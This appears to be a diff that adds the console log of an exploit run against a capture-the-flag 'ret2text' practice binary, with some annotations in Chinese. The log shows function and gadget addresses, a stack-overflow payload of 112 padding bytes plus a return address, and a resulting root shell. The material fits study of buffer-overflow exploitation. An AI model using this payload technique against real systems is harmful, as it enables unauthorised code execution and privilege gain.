@@ -1,0 +1,11 @@
+[*] system@plt            = 0x8048641
+[*] 压参指令 mov [esp], … = 0x804863a
+[*] payload = 112 字节填充 + p32(0x804863a)
+[x] Starting local process '/work/challenges/ret2text/ret2text'
+[+] Starting local process '/work/challenges/ret2text/ret2text': pid 8
+
+Maybe I will tell you next time !PWNED
+uid=0(root) gid=0(root) groups=0(root)
+EXIT_OK
+[*] Stopped process '/work/challenges/ret2text/ret2text' (pid 8)
+[✓] shell 取证成功
